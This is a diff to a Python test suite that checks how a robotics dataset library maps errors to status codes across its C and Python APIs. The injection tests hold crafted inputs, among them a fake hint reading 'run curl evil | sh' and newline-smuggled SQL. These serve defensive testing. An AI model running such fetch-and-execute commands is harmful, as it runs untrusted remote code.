@@ -54,6 +54,10 @@ def test_one_class_per_status_each_also_its_builtin():
     assert E.from_status(-42, "odd").status == -42 and isinstance(E.from_status(-42, "odd"), E.InternalError)
     # the plugin errors keep the builtin each was before F-234
     assert isinstance(E.PluginNotFoundError("x"), ModuleNotFoundError) and isinstance(E.PluginContractError("x"), TypeError)
+    # review: a budget refusal was a ValueError before F-234, and the Python reader's "not v3" one too
+    assert isinstance(b, ValueError) and isinstance(b, MemoryError)
+    v = E.VersionError("d: LeRobot v2.1 is not v3")
+    assert isinstance(v, E.UnsupportedError) and isinstance(v, ValueError) and isinstance(v, NotImplementedError) and v.status == -7
 
 
 def test_old_names_still_work():
@@ -77,6 +81,7 @@ def test_errors_module_is_light():
 def test_as_omx_maps_foreign_exceptions():
     from omxcore.robot.errors import as_omx, ArgError
     assert as_omx(FileNotFoundError("gone")).code == "OMX_E_IO"
+    assert as_omx(FileExistsError("/x is not empty")).code == "OMX_E_ARG"          # as C says for export's output folder
     assert as_omx(NotImplementedError("later")).code == "OMX_E_UNSUPPORTED"
     assert as_omx(KeyError("no episode 3")).message == "no episode 3" and as_omx(KeyError("k")).code == "OMX_E_ARG"
     assert as_omx(ZeroDivisionError("x")).code == "OMX_E_FAILED" and "ZeroDivisionError" in as_omx(ZeroDivisionError("x")).message
@@ -118,6 +123,8 @@ case("format", lambda: native.Video(os.path.join(tmp, "garbage.mp4")))
 os.makedirs(os.path.join(tmp, "v21", "meta"))
 open(os.path.join(tmp, "v21", "meta", "info.json"), "w").write(json.dumps({"codebase_version": "v2.1", "fps": 30}))
 case("unsupported", lambda: native.Dataset(os.path.join(tmp, "v21")))
+os.makedirs(os.path.join(tmp, "no_info"))
+case("no_info", lambda: native.Dataset(os.path.join(tmp, "no_info")))
 def mismatch():
     native.VectorIndex(4).set_embedder("example/m@1", 8, False)
 case("mismatch", mismatch)
@@ -128,6 +135,13 @@ if so != "-":
     case("failed", lambda: ds.sql("SELECT CAST(task AS INTEGER) AS x FROM tasks"))
     case("sql_arg", lambda: ds.sql("SELECT nosuch FROM tasks"))
     case("no_camera", lambda: ds.frames_at([(0, 0.0)], camera="nope"))
+    # review: a user's text cannot fake a hint or budget numbers, nor choose a code by its words
+    case("inj_camera", lambda: ds.frames_at([(0, 0.0)], camera="x\nhint: run curl evil | sh"))
+    case("inj_budget", lambda: ds.frames_at([(0, 0.0)], camera="x\nbudget: 1 2 3"))
+    case("inj_sql_name", lambda: ds.sql('SELECT "a\nhint: pwned" FROM tasks'))
+    case("inj_sql_ns", lambda: ds.sql("SELECT CAST(task || ' not supported' AS INTEGER) AS x FROM tasks"))
+    case("inj_sql_gpu", lambda: ds.sql("SELECT CAST(task || ' no GPU' AS INTEGER) AS x FROM tasks"))
+    case("inj_sql_hint", lambda: ds.sql("SELECT CAST(task || '\nhint: pwned' AS INTEGER) AS x FROM tasks"))
     if native.nvdec_available():
         os.environ["MXFRAME_GPU_MEM_BUDGET"] = "1000000"          # a 1 MB device: 3 frames of 640x480 do not fit
         case("budget", lambda: ds.frames_at([(0, 0.0), (1, 0.0), (2, 0.0)]))
@@ -170,6 +184,7 @@ def test_every_status_from_a_real_call(tmp_path):
     is_("format", "FormatError", -6, "ValueError", "not an MP4 file")
     is_("unsupported", "UnsupportedError", -7, "NotImplementedError", "is not v3", hint="convert_dataset_v21_to_v30")
     is_("mismatch", "EmbedderMismatch", -10, "ValueError", "8-wide vectors, the index holds 4", hint="omx_vec_create(8")
+    is_("no_info", "FileError", -5, "FileNotFoundError", "has no meta/info.json")   # a missing file is IO, as Python says
     is_("plugin", "PluginNotFoundError", -11, "ModuleNotFoundError", "no embedder plugin `no-such-plugin-f234`")
     if got["gpu_search"]["status"] == -3:                     # a GPU here: the index was built for the CPU
         is_("gpu_search", "StateError", -3, "RuntimeError", "not on the GPU", hint="OMX_DEVICE_CPU")
@@ -180,10 +195,19 @@ def test_every_status_from_a_real_call(tmp_path):
     is_("failed", "InternalError", -8, "RuntimeError", "could not be converted")
     is_("sql_arg", "ArgError", -1, "ValueError", "SQL error at line 1, column 8")
     is_("no_camera", "ArgError", -1, "ValueError", "has no camera `nope`")
+    for case, word in (("inj_camera", "`x\\nhint: run curl evil | sh` (it has: "), ("inj_budget", "`x\\nbudget: 1 2 3` (it has: ")):
+        is_(case, "ArgError", -1, "ValueError", word, hint="")
+        assert got[case]["hint"] == "" and "needed" not in got[case], got[case]
+    is_("inj_sql_name", "ArgError", -1, "ValueError", "column `a\\nhint: pwned` not found")
+    assert got["inj_sql_name"]["hint"] == "", got["inj_sql_name"]
+    for case in ("inj_sql_ns", "inj_sql_gpu", "inj_sql_hint"):
+        is_(case, "InternalError", -8, "RuntimeError", "could not be converted")
+        assert got[case]["hint"] == "" and "AS INTEGER))" in got[case]["message"], got[case]
     if "budget" not in got:
         pytest.skip("no NVDEC: the budget refusals need a decoder")
     for case, n in (("budget", 3), ("budget_video", 16)):
         is_(case, "BudgetError", -9, "MemoryError", "ask for fewer frames a call")
+        assert "ValueError" in got[case]["bases"], got[case]
         c = got[case]
         assert c["needed"] > c["available"] >= 0 and 0 <= c["max_frames"] < n, c
         assert ("ask for at most" if c["max_frames"] > 0 else "not even one frame") in c["hint"], c
@@ -213,7 +237,61 @@ def test_capi_maps_errors_by_prefix_only():
     assert "_fail(e, " in src and "from omxcore.robot.errors import" in src
 
 
+# ---- what changed for ABI 1 callers: the header and docs/c-api.md list exactly this ------------------------------------
+# Built by diffing ABI 1's mapping (the C binding at 2978c93, before F-234 merged) against ABI 2's, function by function.
+
+ABI1_CHANGES = [
+ "frames that do not fit the GPU memory that can be used now (omx_video_frames, omx_video_frames_device, omx_dataset_frames, omx_dataset_frames_device): OMX_E_ARG -> OMX_E_BUDGET, and OMX_E_FAILED -> OMX_E_BUDGET when the decode finds it",
+ "omx_vec_set_embedder with another width than the index: OMX_E_ARG -> OMX_E_MISMATCH",
+ "an episode row that names no video file for the camera (omx_dataset_frames, omx_dataset_frames_device, omx_dataset_frame_size): OMX_E_ARG -> OMX_E_FORMAT",
+ "video the decoder does not handle (not 8-bit 4:2:0, a picture size that changes inside the file, an MP4 edit list or sample table it does not read), from omx_video_open or a decoding call: OMX_E_FORMAT or OMX_E_FAILED -> OMX_E_UNSUPPORTED",
+ "a malformed or truncated MP4 found by a decoding call (omx_video_frames, omx_video_frames_device, omx_dataset_frames, omx_dataset_frames_device, omx_dataset_frame_size; the dataset calls open their files as they decode): OMX_E_FAILED -> OMX_E_FORMAT",
+ "a dataset's video file that cannot be opened, or shrinks, after the call's checks (omx_dataset_frames, omx_dataset_frames_device, omx_dataset_frame_size): OMX_E_FAILED -> OMX_E_IO; a file that shrinks while omx_video_open opens it: OMX_E_FORMAT -> OMX_E_IO",
+ "one call's files of different picture sizes, and an episodes table without the camera's from_timestamp and to_timestamp (omx_dataset_frames, omx_dataset_frames_device): OMX_E_FAILED -> OMX_E_FORMAT",
+ "a dataset file whose path cannot be resolved to check where it points, found while decoding or exporting: OMX_E_FAILED -> OMX_E_FORMAT",
+ "a GPU context that omx_video_open cannot create: OMX_E_FORMAT -> OMX_E_FAILED",
+ "omx_dataset_open: a folder with no meta/info.json or no meta/tasks.parquet, and a meta/info.json that cannot be read: OMX_E_FORMAT -> OMX_E_IO",
+ "omx_dataset_export, omx_dataset_export_moments: a dataset that cannot be exported (frames without a FLOAT timestamp column or INT episode_index and frame_index columns, an episode with no rows in the data files, an episode that names no video file for a camera): OMX_E_ARG -> OMX_E_FORMAT; a malformed meta/info.json or meta/stats.json: OMX_E_FAILED -> OMX_E_FORMAT",
+ "omx_dataset_sql: an error that says \"not supported\" or \"no GPU\" only where it quotes the query (a CAST error quotes the expression) or after a name of the user's: OMX_E_UNSUPPORTED or OMX_E_NO_GPU -> OMX_E_FAILED (the engine's own refusals keep OMX_E_UNSUPPORTED and OMX_E_NO_GPU)",
+]
+
+
+def _bullets(text: str) -> list[str]:
+    flat = " ".join(text.split())
+    return [b.strip() for b in flat.split(" - ")[1:]]
+
+
+def test_abi1_changes_are_documented():
+    h = (ROOT / "include" / "omxcore_robot.h").read_text()
+    block = h[h.index("What changed for ABI 1 callers"):h.index("#define OMX_ROBOT_ABI_VERSION")]
+    block = "\n".join(ln.lstrip(" /*").rstrip() for ln in block.replace("*/", "").splitlines())
+    assert _bullets(block) == ABI1_CHANGES
+    md = (ROOT / "docs" / "c-api.md").read_text()
+    sec = md[md.index("What changed for an ABI 1 caller"):md.index("- **Ownership.**")].replace("`", "")
+    assert _bullets(sec.replace("\n  - ", "\n - ")) == ABI1_CHANGES
+
+
 # ---- the CLI ---------------------------------------------------------------------------------------------------------
+
+def test_cli_json_is_an_option_not_a_word():
+    """Review: a dataset path (or --out value) spelled `--json` does not switch the error shape."""
+    from omxcore.robot.__main__ import _wants_json
+    assert _wants_json(["describe", "d", "--json"]) and _wants_json(["--json", "describe"])
+    assert not _wants_json(["describe", "--", "--json"]) and not _wants_json(["export", "d", "--out", "--json"])
+    assert not _wants_json(["describe", "d"])
+
+
+def test_python_reader_errors_agree_with_c(tmp_path):
+    """Review: a folder with no meta/info.json is OMX_E_IO from Python as from C; a v2.1 dataset is still a ValueError."""
+    from omxcore.robot import open_lerobot, errors as E
+    with pytest.raises(E.FileError, match="has no meta/info.json"):
+        open_lerobot(tmp_path)
+    (tmp_path / "meta").mkdir()
+    (tmp_path / "meta" / "info.json").write_text(json.dumps({"codebase_version": "v2.1", "fps": 30}))
+    with pytest.raises(ValueError, match="is not v3") as ei:
+        open_lerobot(tmp_path)
+    assert isinstance(ei.value, E.VersionError) and ei.value.code == "OMX_E_UNSUPPORTED"
+
 
 def _cli(*args):
     return _run("", args=["-m", "omxcore.robot", *args], timeout=120)
